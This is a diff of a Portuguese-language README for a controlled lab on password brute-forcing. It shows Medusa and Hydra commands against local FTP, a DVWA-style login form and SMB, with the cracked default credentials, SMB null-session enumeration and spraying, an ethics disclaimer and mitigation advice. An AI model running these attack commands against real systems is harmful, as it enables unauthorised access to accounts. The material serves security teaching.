@@ -1,12 +1,12 @@
-# 🔐 Ataques de Força Bruta com Medusa e Kali Linux
+# Ataques de Força Bruta com Medusa e Kali Linux
 
 Laboratório controlado demonstrando **ataques de força bruta de senhas** com **Medusa** (e **Hydra**) contra serviços propositalmente vulneráveis — **FTP**, **formulário web (estilo DVWA)** e **SMB** — seguido de **validação de acesso** e **recomendações de mitigação**.
 
-> ⚠️ **Aviso ético e legal.** Todas as atividades foram executadas exclusivamente contra serviços locais (`127.0.0.1`) em ambiente isolado, com finalidade estritamente educacional. Força bruta contra sistemas de terceiros sem autorização formal é crime (Lei 12.737/2012) e viola normas como ISO/IEC 27001 e IEC 62443.
+>  **Aviso ético e legal.** Todas as atividades foram executadas exclusivamente contra serviços locais (`127.0.0.1`) em ambiente isolado, com finalidade estritamente educacional. Força bruta contra sistemas de terceiros sem autorização formal é crime (Lei 12.737/2012) e viola normas como ISO/IEC 27001 e IEC 62443.
 
 ---
 
-## 🧭 Sobre o ambiente
+##Sobre o ambiente
 
 O desafio sugere **duas VMs no VirtualBox** (Kali + Metasploitable 2) em rede *host-only*. A montagem canônica está descrita abaixo. A **execução com captura de evidências** foi feita em uma variação equivalente e autorizada pelo enunciado ("adapte à sua realidade"): **um único host Linux** rodando atacante e alvos. A técnica é idêntica — muda apenas o IP (VM → `127.0.0.1`).
 
@@ -26,7 +26,7 @@ O desafio sugere **duas VMs no VirtualBox** (Kali + Metasploitable 2) em rede *h
 
 ---
 
-## 1️⃣ Força bruta FTP (Medusa)
+##Força bruta FTP (Medusa)
 
 ```bash
 medusa -h 127.0.0.1 -U wordlists/users.txt -P wordlists/passwords.txt -M ftp -t 4
@@ -39,7 +39,7 @@ ACCOUNT FOUND: [ftp] Host: 127.0.0.1 User: msfadmin Password: msfadmin [SUCCESS]
 curl --user msfadmin:msfadmin ftp://127.0.0.1/      # 230 Login successful
 ```
 
-## 2️⃣ Formulário web / DVWA (Hydra)
+##Formulário web / DVWA (Hydra)
 
 ```bash
 hydra -L wordlists/users.txt -P wordlists/passwords.txt 127.0.0.1 -s 5000 \
@@ -49,7 +49,7 @@ hydra -L wordlists/users.txt -P wordlists/passwords.txt 127.0.0.1 -s 5000 \
 [5000][http-post-form] host: 127.0.0.1   login: admin   password: password
 ```
 
-## 3️⃣ Password spraying SMB + enumeração
+##Password spraying SMB + enumeração
 
 ```bash
 # Enumeração (sessão nula)
@@ -65,11 +65,11 @@ ACCOUNT FOUND: [smbnt] User: svc_scada Password: P@ssw0rd [SUCCESS]
 ```bash
 smbclient //127.0.0.1/dados_scada -U svc_scada%P@ssw0rd -c 'ls'
 ```
-> 💡 O módulo `smbnt` exige SMBv1 (como o Samba 3.x do Metasploitable 2). Contra Samba moderno, habilite `server min protocol = NT1`.
+> O módulo `smbnt` exige SMBv1 (como o Samba 3.x do Metasploitable 2). Contra Samba moderno, habilite `server min protocol = NT1`.
 
 ---
 
-## 🛡️ Mitigações
+##Mitigações
 
 **Transversais:** senhas fortes + bloqueio de senhas vazadas · lockout/backoff (fail2ban) · **MFA** · monitoramento de falhas (SIEM) · segmentação de rede.
 
@@ -83,7 +83,7 @@ smbclient //127.0.0.1/dados_scada -U svc_scada%P@ssw0rd -c 'ls'
 
 ---
 
-## 📁 Estrutura
+##Estrutura
 
 ```
 ├── README.md
@@ -92,5 +92,5 @@ smbclient //127.0.0.1/dados_scada -U svc_scada%P@ssw0rd -c 'ls'
 └── evidencias/     # saidas reais dos comandos
 ```
 
-## 📚 Referências
+##Referências
 Medusa · THC-Hydra · Nmap · DVWA · Kali Linux · OWASP (Blocking Brute Force Attacks)
